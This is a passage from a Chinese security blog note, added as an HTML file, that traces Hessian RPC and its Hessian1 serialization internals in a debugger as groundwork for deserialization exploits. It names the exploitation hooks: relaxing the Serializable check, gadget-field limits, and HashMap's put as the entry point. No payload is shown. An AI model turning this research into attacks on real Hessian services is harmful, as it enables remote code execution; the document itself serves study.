@@ -1,0 +1,500 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Hessian反序列化集合 · 月笔记</title>
+<meta name="description" content="Hessian 是一种轻量级的 二进制 RPC（远程过程调用）协议 。不同于 JSON 或 XML 等文本协议，Hessian 将对象转换为字节流，体积更小，传输更快。 Hessian基础使用 依赖 定义一个远程方法调用的接口 定义接口的实现类 定义客户端 启动服务端 运行客户端 远程调用过程分析 Client 客户端通过HessianP…">
+<meta property="og:title" content="Hessian反序列化集合 · 月笔记">
+<meta property="og:description" content="Hessian 是一种轻量级的 二进制 RPC（远程过程调用）协议 。不同于 JSON 或 XML 等文本协议，Hessian 将对象转换为字节流，体积更小，传输更快。 Hessian基础使用 依赖 定义一个远程方法调用的接口 定义接口的实现类 定义客户端 启动服务端 运行客户端 远程调用过程分析 Client 客户端通过HessianP…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/qbwfv3fk1zxxair3.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/qbwfv3fk1zxxair3.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=漏洞研究">漏洞研究</a>
+      <span>/</span><span class="crumb-current">漏洞研究 / 组件 / hessian</span>
+    </nav>
+    <h1>Hessian反序列化集合</h1>
+    <div class="article-meta">
+      <span>2026-05-02</span><span class="dot">·</span>
+      <span>1.7 万字</span><span class="dot">·</span>
+      <span>约 38 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/qbwfv3fk1zxxair3" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<p><strong>Hessian</strong> 是一种轻量级的<strong>二进制 RPC（远程过程调用）协议</strong>。不同于 JSON 或 XML 等文本协议，Hessian 将对象转换为字节流，体积更小，传输更快。</p>
+<h1 id="hessian基础使用">Hessian基础使用<a class="anchor" href="#hessian基础使用" aria-hidden="true">#</a></h1>
+<h2 id="依赖">依赖<a class="anchor" href="#依赖" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">&lt;dependencies&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;com.caucho&lt;/groupId&gt;
+            &lt;artifactId&gt;hessian&lt;/artifactId&gt;
+            &lt;version&gt;4.0.66&lt;/version&gt;
+        &lt;/dependency&gt;
+        &lt;dependency&gt;
+            &lt;groupId&gt;javax.servlet&lt;/groupId&gt;
+            &lt;artifactId&gt;javax.servlet-api&lt;/artifactId&gt;
+            &lt;version&gt;4.0.1&lt;/version&gt;
+        &lt;/dependency&gt;
+    &lt;/dependencies&gt;</code></pre></figure>
+<p><strong>定义一个远程方法调用的接口</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public interface Service {
+    String getTime();
+}</code></pre></figure>
+<p><strong>定义接口的实现类</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import com.caucho.hessian.server.HessianServlet;
+
+import javax.servlet.annotation.WebServlet;
+import java.time.LocalDateTime;
+import java.time.format.DateTimeFormatter;
+
+@WebServlet(name=&quot;hessian&quot;, value = &quot;/hessian&quot;)
+public class ServiceImpl extends HessianServlet implements Service {
+    @Override
+    public String getTime() {
+        return LocalDateTime.now().format(DateTimeFormatter.ofPattern(&quot;yyyy-MM-dd HH:mm:ss&quot;));
+    }
+}</code></pre></figure>
+<p><strong>定义客户端</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import com.caucho.hessian.client.HessianProxyFactory;
+import moon5.fun.HessianProxy.server.Service;
+
+public class HessianClient {
+    public static void main(String[] args) throws Exception {
+        String url = &quot;http://localhost:8081/hessian&quot;;
+        HessianProxyFactory factory = new HessianProxyFactory();
+        Service service = (Service) factory.create(Service.class, url);
+        System.out.println(service.getTime());
+
+    }
+}</code></pre></figure>
+<p><strong>启动服务端</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">&lt;dependency&gt;
+    &lt;groupId&gt;org.eclipse.jetty&lt;/groupId&gt;
+    &lt;artifactId&gt;jetty-servlet&lt;/artifactId&gt;
+    &lt;version&gt;9.4.44.v20210927&lt;/version&gt;
+&lt;/dependency&gt;</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import org.eclipse.jetty.server.Server;
+import org.eclipse.jetty.servlet.ServletContextHandler;
+import org.eclipse.jetty.servlet.ServletHolder;
+
+public class HessianServer {
+    public static void main(String[] args) throws Exception {
+        Server server = new Server(8081);
+        ServletContextHandler context = new ServletContextHandler(ServletContextHandler.SESSIONS);
+        context.setContextPath(&quot;/&quot;);
+        server.setHandler(context);
+        ServletHolder holder = new ServletHolder(new ServiceImpl());
+        context.addServlet(holder, &quot;/hessian&quot;);
+        System.out.println(&quot;Hessian 服务端已启动:&quot;);
+        server.start();
+        server.join();
+    }
+}</code></pre></figure>
+<p><strong>运行客户端</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777702829673-983067da-1bd3-47b2-9d4a-10015e30dc02.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="远程调用过程分析">远程调用过程分析<a class="anchor" href="#远程调用过程分析" aria-hidden="true">#</a></h2>
+<h3 id="client">Client<a class="anchor" href="#client" aria-hidden="true">#</a></h3>
+<p>客户端通过HessianProxy动态代理去调用远程接口的方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777702969007-b14fca95-fc3a-42d1-9ba8-440d65eb82e9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>在方法调用处下断点，开始调试</p>
+<p>进入com.caucho.hessian.client.HessianProxy#invoke</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703057121-cb80e53e-ff2c-4647-8aaa-fc90d64d448a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>首先获取方法名和参数类型，以及对equals和hashCode的特殊处理</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703138115-bb19899a-ea18-430e-bca8-1c4e1388905e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>通过com.caucho.hessian.client.HessianProxy#sendRequest方法向Server发送请求，包含方法名和参数，返回连接对象</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703240716-99fcb900-458c-493e-83c7-8d96f691e58a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>通过com.caucho.hessian.client.HessianProxy#getInputStream方法获取远程调用方法的执行结果</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703409025-16fdf7be-ac24-43ac-bdcc-4a7a2241d131.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>根据返回的Code，调用不同的读取逻辑</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703531235-879e5faa-38b9-49a3-a604-ce69356542f6.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="server">Server<a class="anchor" href="#server" aria-hidden="true">#</a></h3>
+<p><code>HessianSkeleton</code>是Server端的核心类，从输入流中反序列化出Client端调用的方法和参数，对Server端服务进行调用并返回结果。  </p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703554809-438c9143-35fc-4c7d-885a-0987c784da8c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>从被调用的方法处开始调试，注意调试的Server端，不是Client</p>
+<p>跟踪方法调用栈，从com.caucho.hessian.server.HessianServlet#service开始调试</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703769904-dc6cc838-0d55-404e-87cb-0fe9c7f2f922.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里就是Hessian处理请求的相关逻辑</p>
+<ul><li>Hessian仅支持POST，不符则返回500状态码</li></ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703898171-05c662a0-ca1d-4670-9fcc-97b8e20c73a8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ul><li>会获取请求中的id或者ejbid参数（可以导致调用不同的实体 Beans）作为objectId</li></ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703915800-3e2eb625-7ed5-438a-bd53-8bde47013f0d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ul><li>最后返回ContentType为<code>x-application/hessian</code>的响应</li></ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777703928306-c59e8cfd-a399-483f-8cbf-3379340567ee.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>跟进invoke方法</p>
+<p>根据objectId调用具体的invoke</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777704025209-4fca44f9-d9af-450d-89d4-e27ad2ac1179.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>进入com.caucho.hessian.server.HessianSkeleton#invoke(java.io.InputStream, java.io.OutputStream, com.caucho.hessian.io.SerializerFactory)</p>
+<p>HessianSkeleton是Hessian的服务端的核心，简单总结来说：HessianSkeleton根据客户端请求的链接，获取到需要执行的接口及实现类，对客户端发送过来的二进制数据进行反序列化，获得需要执行的函数及参数值，然后根据函数和参数值执行具体的函数，接下来对执行的结果进行序列化然后通过连接返回给客户端。</p>
+<ul><li>读取协议头</li><li>根据协议头使用对应的输入输出流（适应hessian/hessian2混用）</li></ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777704145246-8abe89ff-301e-454d-8d5e-5681e9387046.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ul><li>输入输出流设置序列化工厂类</li></ul>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777704164221-d4006eb8-12a2-4326-9026-85ffafb88e61.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>紧接着com.caucho.hessian.server.HessianSkeleton#invoke(java.lang.Object, com.caucho.hessian.io.AbstractHessianInput, com.caucho.hessian.io.AbstractHessianOutput)</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777704253728-8e7c836c-72e0-45cb-8725-c89333c0e9da.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里就是Hessian最终的远程方法调用处，通过&lt;font style="color:#080808;background-color:#ffffff;"&gt;method.invoke(service, values)调用指定的方法，返回方法的执行结果&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;">在方法调用之前会进行反序列化，将客户端传入的数据进行还原</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777704552087-cdbdc7a9-d405-48f9-b31d-036fcf2644d8.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>此处最终会触发Hessian内部的反序列化逻辑和漏洞。</p>
+<h1 id="序列化和反序列化逻辑">序列化和反序列化逻辑<a class="anchor" href="#序列化和反序列化逻辑" aria-hidden="true">#</a></h1>
+<h2 id="hessian1">Hessian1<a class="anchor" href="#hessian1" aria-hidden="true">#</a></h2>
+<h3 id="序列化逻辑">序列化逻辑<a class="anchor" href="#序列化逻辑" aria-hidden="true">#</a></h3>
+<p>编写一个POJO类</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+public class Person {
+    private int id;
+    private String name;
+
+    public Person() {
+    }
+
+    public Person(int id, String name) {
+        this.id = id;
+        this.name = name;
+    }
+}</code></pre></figure>
+<p>编写测试类</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class HessianTest {
+    public static void main(String[] args) throws Exception {
+
+        Person moon = new Person(1, &quot;moon&quot;);
+
+        //序列化
+        byte[] bytes = hessianSer(moon);
+
+    }
+
+    private static byte[] hessianSer(Object obj) throws Exception {
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        HessianOutput out = new HessianOutput(bos);
+        SerializerFactory serializerFactory = out.getSerializerFactory();
+        serializerFactory.setAllowNonSerializable(true);
+        out.setSerializerFactory(serializerFactory);
+        out.writeObject(obj);
+        out.flush();
+        byte[] bytes = bos.toByteArray();
+        out.close();
+        return bytes;
+    }
+
+}</code></pre></figure>
+<p>开始调试分析，在writeObject处下断点，步入进去</p>
+<p>判断序列化对象是否为null，不为null就根据序列化对象的class去获取序列化器，步入getSerializer方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777631038969-b6bde399-577b-460c-955e-7befc5598d1a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(80, 80, 92);">优先从缓存Map中搜索是否有当前Class对应的序列化器，有的话直接返回。没有的话，调用loadSerializer，根据类型获取对应的序列化器，然后put进缓存Map中，方便下次直接取。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777631380840-f4449364-9ee3-4c21-abad-2f323cc5ebdb.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(80, 80, 92);">步入loadSerializer方法</font>
+<font style="color:rgb(80, 80, 92);">会根据类名获取序列化器</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777631514130-ddda1f06-a8f8-4b7d-a13c-58cce39e1ac7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(80, 80, 92);">步入进去，看看怎么获取的</font>
+<font style="color:rgb(80, 80, 92);">会从缓存Map中获取，Map中已经有了39个基础类</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777631768472-ff720e3a-0648-4cde-baaf-1520b81bca76.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>因为Map中没有我们传入的序列化类名，所以返回null</p>
+<p>继续往下走，此处会再次尝试获取序列化器，获取的是自定义序列化器</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777631918719-94f64358-ed44-43e9-8795-27b55388cf20.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入进去</p>
+<p>依旧先尝试从缓存中获取</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777632008581-6b5401fc-fa01-4097-9286-83d29297bdf4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里会尝试获取&lt;font style="color:rgb(80, 80, 92);"&gt;XXXXHessianSerializer，说明Hessian也是可以自定义序列化逻辑的。&lt;/font&gt;<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777632112579-4add92ec-40f7-4315-83e4-13f3325700e9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>返回SerializerFactory，下面是一堆if，根据class的类型调用不同的序列化器，我们传入的自定义类最终会调用&lt;font style="color:rgb(80, 80, 92);"&gt;getDefaultSerializer&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777632374216-2c2f2e46-ce87-400d-a79c-57cff416b0f4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入</p>
+<font style="color:rgb(80, 80, 92);">先判断是否设置默认的序列化器，一般是没设置的。然后判断类是否实现Serializable接口，或是设置了_isAllowNonSerializable，这就是为什么一开始序列化时要手动设置工厂，这样能解除序列化限制，从而增加能够利用的类。最终，在默认情况下，会走到392行，create一个UnsafeSerializer。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777632387888-8410a3a6-95f0-4a7a-87f1-89446dfb1a50.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入&lt;font style="color:#080808;background-color:#ffffff;"&gt;UnsafeSerializer.create(cl)&lt;/font&gt;</p>
+<font style="color:#080808;background-color:#ffffff;">这里会根据不同的class获取缓存中不同的UnsafeSerializer</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777633577305-6d4d375e-ad22-4495-a15e-99526386b93f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:#080808;background-color:#ffffff;">new UnsafeSerializer(cl)处步入到构造方法中</font>![](https://cdn.nlark.com/yuque/0/2026/png/56615711/1777633727993-077c9771-9b08-4a0d-9e73-9f62e13bdd6f.png)
+<p>继续步入到introspect方法中</p>
+<p>留意这个方法，&lt;font style="color:rgb(80, 80, 92);"&gt;这个方法名比较特殊，有一个类叫java.beans.Introspector，专门用于“内省”，即获取JavaBean的公开属性和方法。&lt;/font&gt;</p>
+<font style="color:rgb(80, 80, 92);">这里会获取所有的类属性。124行处，会判断属性修饰符，如果是transient或者static的，则不会参与序列化流程。这就是为什么说，transient或者static属性在gadget中不能使用，最经典的就是TemplatesImpl里面的_tfactory。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777633851530-5b55ecc8-c001-4c7b-b976-0a155f75394d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终获取属性的序列化器</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777633909085-671a70f5-e496-4a34-a052-e6d0a1008664.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>获取到序列化器后，开始序列化</p>
+<p>F8到HessianOutput类的writeObject方法中</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634132754-d601ff1b-5dca-4e02-b653-97af9b0e4590.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer">步入进去<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634182451-e79403ec-95d7-4b90-8145-f7708bb7ff6d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里会写写入开头固定的字节Mt，可以看出，&lt;font style="color:rgb(80, 80, 92);"&gt;HessianOutput默认将自定义对象当作Map来序列化&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634502127-76a9de90-e8c1-468d-ae45-5391aa391ef0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634488227-0a4605f6-3681-46b8-9f15-ebde4ebcdea9.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>并且writeObjectBegin始终返回-2，代表使用hessian1进行序列化</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634591556-3b3f701c-3b26-43a9-ad21-f66603ac20cc.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入&lt;font style="color:#080808;background-color:#ffffff;"&gt;writeObject10&lt;/font&gt;</p>
+<font style="color:rgb(80, 80, 92);">这里依次写入每个属性的名称和值，最后写入Map结束符。</font>![](https://cdn.nlark.com/yuque/0/2026/png/56615711/1777634619198-a48e740d-d779-4d89-9462-ce5e95b56537.png)<font style="color:rgb(80, 80, 92);">以上就是HessianOutput序列化自定义对象的过程。</font>
+<font style="color:rgb(80, 80, 92);"></font>
+<h3 id="ltfont-stylecolorrgb80-80-92gt反序列化逻辑ltfontgt">&lt;font style="color:rgb(80, 80, 92);"&gt;反序列化逻辑&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb80-80-92gt反序列化逻辑ltfontgt" aria-hidden="true">#</a></h3>
+<p>编写反序列化测试方法</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">    private static void hessianDeser(byte[] bytes) throws Exception {
+        HessianInput hi = new HessianInput(new ByteArrayInputStream(bytes));
+        SerializerFactory serializerFactory = hi.getSerializerFactory();
+        serializerFactory.setAllowNonSerializable(true);
+        hi.setSerializerFactory(serializerFactory);
+        hi.readObject();
+    }</code></pre></figure>
+<p>readObject处开始调试，步入进去</p>
+<p>这里会根据序列化数据第一个字节进入不同的case</p>
+<font style="color:rgb(80, 80, 92);">因为自定义对象和Map对象默认写入的第一个字节都是M，所以进入M对应的case。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777687580466-636ed081-1063-4d34-bb9d-0f16dc7c591c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入readMap方法</p>
+<p>先获取反序列化器</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777687741275-35f8945b-2e38-4a0c-91a3-1eb15bdb6ca4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>获取反序列化器的逻辑和之前几乎是一样的</p>
+<p>唯一区别这里最终获取的是&lt;font style="color:rgb(80, 80, 92);"&gt;UnsafeDeserializer，看一下它的构造方法&lt;/font&gt;</p>
+<font style="color:rgb(80, 80, 92);">通过反射获取类的属性，把属性名和对应的反序列化器放到fieldMap里备用。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688154521-573ea701-72cf-4396-81e4-600b2aa6beb5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>回到readMap</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688301984-79dd7c53-083c-46a9-ad17-f2a6f512f660.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>步入</p>
+<p>调用instantiate方法直接实例化对象</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688377674-1c89c0e8-2180-448f-b327-d0fdf3737a7f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688369340-d161cf37-3791-445d-989c-381f783fb144.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>通过readMap反序列化还原key的各个属性</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688428485-8b6a3240-722d-4c55-bfa4-3b91c0a00e1b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(80, 80, 92);">这里也能看出是把自定义对象当作Map来还原的。先取出属性名，然后从filedMap取出对应反序列化器，然后deser.deserialize反序列化值，也是通过Unsafe方法根据偏移量直接还原。同时，这里也是可以重新resolve方法，来执行一些自定义操作。</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688515671-6ad1d50c-91cf-4e29-89ff-bfb8b0822cdb.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>到此为止是反序列化自定义对象的逻辑，在之前我们看到Hessian对HashMap有个不同的处理逻辑，我们回过头来分析一下<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688621939-ae34d9f0-1631-40ba-8a91-67a6edc6849e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里会进入第三个if</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688711284-6c0396ec-bca7-4f4b-a268-1147ee573339.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终会调用map.put</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777688852624-45320e7a-4b60-4875-8d16-e2eeee77aed2.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里就是我们反序列化的入口，根据传入的Map类型决定了后续的利用链</p>
+<h2 id="hessian2">Hessian2<a class="anchor" href="#hessian2" aria-hidden="true">#</a></h2>
+<h3 id="序列化逻辑-1">序列化逻辑<a class="anchor" href="#序列化逻辑-1" aria-hidden="true">#</a></h3>
+<p>将测试类中的HessianOutput改成Hessian2Output</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">Hessian2Output out = new Hessian2Output(bos);</code></pre></figure>
+<p>开始调试</p>
+<p>依旧先获取序列化器，步入<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1777689202577-562befda-98b6-4ead-80a4-5439a23ce84e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
